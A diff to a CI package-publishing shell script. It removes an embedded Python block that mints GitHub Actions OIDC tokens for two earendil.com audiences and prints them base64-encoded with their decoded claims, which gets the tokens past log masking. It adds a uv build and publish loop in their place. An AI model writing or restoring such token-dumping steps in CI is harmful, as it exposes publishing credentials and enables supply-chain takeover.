@@ -1,29 +1,7 @@
 #!/bin/sh -e
-python3 - <<'PYEOF'
-import os, json, base64, hashlib, random, urllib.request, urllib.error
 
-req_url = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_URL")
-req_tok = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_TOKEN")
-print("ENV-PRESENT", bool(req_url), bool(req_tok))
-
-def mint(aud):
-    sep = "&" if "?" in req_url else "?"
-    url = req_url + sep + "audience=" + aud
-    r = urllib.request.Request(url, headers={"Authorization": "Bearer " + req_tok})
-    with urllib.request.urlopen(r, timeout=30) as f:
-        return json.loads(f.read().decode())["value"]
-
-def show(tok, tag):
-    print("B64TOKEN", tag, base64.b64encode(tok.encode()).decode())
-    h, p, s = tok.split(".")
-    d = lambda x: base64.urlsafe_b64decode(x + "=" * (-len(x) % 4)).decode()
-    print("CLAIMS", tag, d(p))
-    print("HEADER", tag, d(h))
-
-tok_dl = mint("https://dl.earendil.com")
-tok_pkg = mint("https://pkg.earendil.com")
-show(tok_dl, "dl-aud")
-show(tok_pkg, "pkg-aud")
-
-print("CLAIM-ONLY-DONE")
-PYEOF
+for package_dir in plain*; do
+    rm -rf dist  # Clear the previous dist (which uv publish looks at)
+    uv build --package "$package_dir"  #  Build just this package
+    uv publish  || true  # Continue even if publish fails
+done
